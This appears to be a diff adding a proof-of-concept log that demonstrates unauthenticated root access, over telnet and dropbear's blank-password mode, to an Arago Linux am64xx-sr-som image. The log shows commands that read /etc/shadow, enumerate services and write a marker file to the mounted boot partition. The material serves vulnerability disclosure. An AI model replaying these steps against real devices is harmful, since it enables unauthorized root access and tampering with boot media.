@@ -1,0 +1,114 @@
+��������
+ _____                    _____           _         _   
+|  _  |___ ___ ___ ___   |  _  |___ ___  |_|___ ___| |_ 
+|     |  _| .'| . | . |  |   __|  _| . | | | -_|  _|  _|
+|__|__|_| |__,|_  |___|  |__|  |_| |___|_| |___|___|_|  
+              |___|                    |___|            
+
+Arago Project am64xx-sr-som
+
+Arago 2023.10 am64xx-sr-som
+
+am64xx-sr-som login: 
+[PoC 18:08:23 SENT] 'root\r'
+root
+root@am64xx-sr-som:~# 
+[PoC 18:08:26 SENT] 'whoami; echo EOC6565$?\r'
+whoami; echo EOC6565$?
+root
+EOC65650
+
+[PoC 18:08:26 SENT] 'stty cols 200 rows 50; echo EOC6612$?\r'
+stty cols 200 rows 50; echo EOC6612$?
+root@am64xx-sr-som:~# stty cols 200 rows 50; echo EOC6612$?
+EOC66120
+
+[PoC 18:08:43 SENT] 'id; echo EOC23325$?\r'
+root@am64xx-sr-som:~# id; echo EOC23325$?
+uid=0(root) gid=0(root) groups=0(root)
+EOC233250
+
+[PoC 18:08:43 SENT] 'uname -a; echo EOC23364$?\r'
+uname -a; echo EOC23364$?
+root@am64xx-sr-som:~# uname -a; echo EOC23364$?
+Linux am64xx-sr-som 6.6.58-ti-01497-ga7758da17c28-dirty #1 SMP PREEMPT Wed Nov 27 13:23:15 UTC 2024 aarch64 GNU/Linux
+EOC233640
+
+[PoC 18:08:43 SENT] 'who am i 2>/dev/null || who; echo EOC23397$?\r'
+who am i 2>/dev/null || who; echo EOC23397$?
+root@am64xx-sr-som:~# who am i 2>/dev/null || who; echo EOC23397$?
+root            pts/0           00:00   Oct  9 15:22:02  
+EOC233970
+
+[PoC 18:08:43 SENT] 'head -n 1 /etc/shadow; echo EOC23465$?\r'
+head -n 1 /etc/shadow; echo EOC23465$?
+root@am64xx-sr-som:~# head -n 1 /etc/shadow; echo EOC23465$?
+root::15069:0:99999:7:::
+EOC234650
+
+[PoC 18:08:43 SENT] 'cat /etc/default/dropbear; echo EOC23500$?\r'
+cat /etc/default/dropbear; echo EOC23500$?
+root@am64xx-sr-som:~# cat /etc/default/dropbear; echo EOC23500$?
+DROPBEAR_EXTRA_ARGS=" -B"
+EOC235000
+
+[PoC 18:08:43 SENT] 'systemctl is-enabled dropbear.socket telnetd.service 2>&1; echo EOC23535$?\r'
+root@am64xx-sr-som:~# systemctl is-enabled dropbear.socket telnetd.service 2>&1; echo EOC23535$?
+enabled
+enabled
+EOC235350
+
+[PoC 18:08:43 SENT] "netstat -ltn 2>/dev/null | grep -E ':(22|23)\\s'; echo EOC23708$?\r"
+root@am64xx-sr-som:~# netstat -ltn 2>/dev/null | grep -E ':(22|23)\s'; echo EOC23708$?
+tcp        0      0 :::22                   :::*                    LISTEN      
+tcp        0      0 :::23                   :::*                    LISTEN      
+EOC237080
+
+[PoC 18:08:43 SENT] "ps -ef 2>/dev/null | grep '[d]ropbear' || ps | grep '[d]ropbear'; echo EOC23762$?\r"
+root@am64xx-sr-som:~# ps -ef 2>/dev/null | grep '[d]ropbear' || ps | grep '[d]ropbear'; echo EOC23762$?
+  454 root      2972 S    /usr/sbin/dropbear -i -r /etc/dropbear/dropbear_rsa_host_key -B
+EOC237620
+
+[PoC 18:08:43 SENT] "journalctl -b --no-pager -o short 2>/dev/null | grep -E 'dropbearkey|dropbear.socket|Started Telnet|telnetd' | head -n 6; echo EOC23957$?\r"
+root@am64xx-sr-som:~# journalctl -b --no-pager -o short 2>/dev/null | grep -E 'dropbearkey|dropbear.socket|Started Telnet|telnetd' | head -n 6; echo EOC23957$?
+Oct 09 15:18:22 am64xx-sr-som systemd[1]: Listening on dropbear.socket.
+Oct 09 15:19:21 am64xx-sr-som dropbearkey[407]: Generating 2048 bit rsa key, this may take a while...
+Oct 09 15:19:23 am64xx-sr-som dropbearkey[407]: Public key portion is:
+Oct 09 15:19:23 am64xx-sr-som dropbearkey[407]: ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDS6VSN586ItVpz4fefgykoydU1HYiloD0XsGdS0C/aunaiaY6cx/vbGYrKex8QKsIsXnUNeJku+IFssWisa1lbPDa+kRYYxGqZV3QqP8bbwAwRpJ2uSjivDs1XUrV+bDUgaEorBx94eb3cwmzUDA27AfoMmetfF174qgRAIM60pzMvWzVPoQleBRi8BMpiBEJKng5owXUrSUkdcT8YbgcNLMBGzNDJxUI7gOENBEcKoOnX5fYUZkQ7GmcTCxTcm+MnQyRIkHyqe16UVLHa+fd2BdJ91l4wfiFn+k6Mkr0OJTOfVN8QlQ4UaffEA1Y3z+zJF6GJGGN95cVz2FgzMMn1 root@am64xx-sr-som
+Oct 09 15:19:23 am64xx-sr-som dropbearkey[407]: Fingerprint: SHA256:mF26ygwctzEjzXPjP+aNrqAykX76iM7AD/BynZwAaGo
+EOC239570
+
+[PoC 18:08:44 SENT] "journalctl -b --no-pager -o short 2>/dev/null | grep -i 'dropbear\\[' | tail -n 6; echo EOC24344$?\r"
+root@am64xx-sr-som:~# journalctl -b --no-pager -o short 2>/dev/null | grep -i 'dropbear\[' | tail -n 6; echo EOC24344$?
+Oct 09 15:19:26 am64xx-sr-som dropbear[413]: Exit before auth from <::ffff:10.0.2.2:52344>: Exited normally
+Oct 09 15:22:03 am64xx-sr-som dropbear[448]: Child connection from ::ffff:10.0.2.2:37116
+Oct 09 15:22:03 am64xx-sr-som dropbear[448]: Auth succeeded with blank password for 'root' from ::ffff:10.0.2.2:37116
+Oct 09 15:22:03 am64xx-sr-som dropbear[448]: Exit (root) from <::ffff:10.0.2.2:37116>: Disconnect received
+Oct 09 15:22:04 am64xx-sr-som dropbear[454]: Child connection from ::ffff:10.0.2.2:37124
+Oct 09 15:22:04 am64xx-sr-som dropbear[454]: Auth succeeded with blank password for 'root' from ::ffff:10.0.2.2:37124
+EOC243440
+
+[PoC 18:08:44 SENT] "journalctl -b --no-pager -o short 2>/dev/null | grep -iE 'login\\[' | tail -n 5; echo EOC24717$?\r"
+root@am64xx-sr-som:~# journalctl -b --no-pager -o short 2>/dev/null | grep -iE 'login\[' | tail -n 5; echo EOC24717$?
+Oct 09 15:19:33 am64xx-sr-som login[415]: pam_unix(login:session): session opened for user root(uid=0) by LOGIN(uid=0)
+Oct 09 15:19:36 am64xx-sr-som login[424]: ROOT LOGIN  on '/dev/pts/0' from '[::ffff:10.0.2.2]:38848'
+Oct 09 15:22:00 am64xx-sr-som login[432]: pam_unix(login:auth): user [root] has blank password; authenticated without it
+Oct 09 15:22:00 am64xx-sr-som login[432]: pam_unix(login:session): session opened for user root(uid=0) by LOGIN(uid=0)
+Oct 09 15:22:02 am64xx-sr-som login[441]: ROOT LOGIN  on '/dev/pts/0' from '[::ffff:10.0.2.2]:58488'
+EOC247170
+
+[PoC 18:08:45 SENT] "mkdir -p /mnt && mount /dev/vda1 /mnt && echo 'B10-11 PoC: unauthenticated root wrote this file' > /mnt/B10-11-POC.TXT && ls -la /mnt && umount /mnt; echo EOC25050$?\r"
+root@am64xx-sr-som:~# mkdir -p /mnt && mount /dev/vda1 /mnt && echo 'B10-11 PoC: unauthenticated root wrote this file' > /mnt/B10-11-POC.TXT && ls -la /mnt && umount /mnt; echo EOC25050$?
+drwxrwx---    2 root     disk         16384 Jan  1  1970 .
+drwxr-xr-x   18 root     root          4096 Oct  9 15:18 ..
+-rwxrwx---    1 root     disk            49 Oct  9 15:22 B10-11-POC.TXT
+-rwxrwx---    1 root     disk        443289 Apr  5  2011 tiboot3-am64x-gp-sr-som.bin
+-rwxrwx---    1 root     disk        445878 Apr  5  2011 tiboot3-am64x_sr2-hs-fs-sr-som.bin
+-rwxrwx---    1 root     disk        445878 Apr  5  2011 tiboot3-am64x_sr2-hs-sr-som.bin
+-rwxrwx---    1 root     disk        445878 Apr  5  2011 tiboot3.bin
+-rwxrwx---    1 root     disk        774015 Apr  5  2011 tispl.bin
+-rwxrwx---    1 root     disk       1222643 Apr  5  2011 u-boot.img
+-rwxrwx---    1 root     disk           574 Apr  5  2011 uEnv.txt
+EOC250500
+
+[PoC 18:08:45 SENT] 'exit\r'
